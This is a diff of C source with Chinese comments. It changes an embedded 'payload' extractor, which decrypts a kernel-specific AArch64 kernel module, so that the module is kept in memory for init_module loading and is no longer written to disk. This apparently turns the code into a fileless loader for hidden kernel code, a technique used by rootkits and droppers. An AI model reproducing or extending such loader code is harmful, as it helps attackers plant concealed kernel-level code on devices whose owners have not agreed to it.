@@ -447,15 +447,15 @@ void QM_payload_set_family(const char *fam)
 	QM_payload_family = fam ? fam : "";
 }
 
-int QM_payload_extract(const char *dest)
+static int payload_read_image(const struct QM_payload **hit_out,
+			      unsigned char **buf_out, size_t *len_out)
 {
 	char release[128];
 	const struct QM_payload *hit;
 	unsigned char key[32];
 	unsigned char *plain = NULL;
 	size_t plainlen = 0;
-	int i, fd, rc = WPE_OK;
-	ssize_t w;
+	int i;
 
 	if (QM_payload_cnt <= 0)
 		return WPE_NO_PAYLOAD;
@@ -574,7 +574,7 @@ int QM_payload_extract(const char *dest)
 		}
 	}
 
-	/* 到这里 plain 才是最终要 insmod 的 .ko，必须是 AArch64 ELF */
+	/* 到这里 plain 才是最终要 init_module 加载的 .ko，必须是 AArch64 ELF */
 	if (plainlen < 64 || memcmp(plain, "\177ELF", 4) != 0) {
 		unsigned int a = plainlen > 0 ? plain[0] : 0;
 		unsigned int b = plainlen > 1 ? plain[1] : 0;
@@ -598,24 +598,22 @@ int QM_payload_extract(const char *dest)
 	if (!plain)
 		return WPE_IO;
 
-	fd = open(dest, O_WRONLY | O_CREAT | O_TRUNC, 0755);
-	if (fd < 0) {
-		printf("[+] 写 %s 失败: %s\n", dest, strerror(errno));
-		memset(plain, 0, plainlen);
-		free(plain);
-		return WPE_IO;
-	}
-	w = write(fd, plain, plainlen);
-	close(fd);
-	memset(plain, 0, plainlen);
-	free(plain);
+	*hit_out = hit;
+	*buf_out = plain;
+	*len_out = plainlen;
+	return WPE_OK;
+}
 
-	if (w != (ssize_t)plainlen) {
-		printf("[+] 写入不完整: %zd / %zu\n", w, plainlen);
-		return WPE_IO;
-	}
+int QM_payload_get_image(unsigned char **buf, size_t *len)
+{
+	const struct QM_payload *hit = NULL;
+	int rc;
 
-	printf("\033[36m[+]\033[0m 载荷 \033[32m%s\033[0m → %s (%zu 字节)\n",
-	       hit->kver, dest, plainlen);
+	if (!buf || !len)
+		return WPE_IO;
+	rc = payload_read_image(&hit, buf, len);
+	if (rc == WPE_OK)
+		printf("\033[36m[+]\033[0m 载荷 \033[32m%s\033[0m → 内存 (%zu 字节)\n",
+		       hit->kver, *len);
 	return rc;
 }
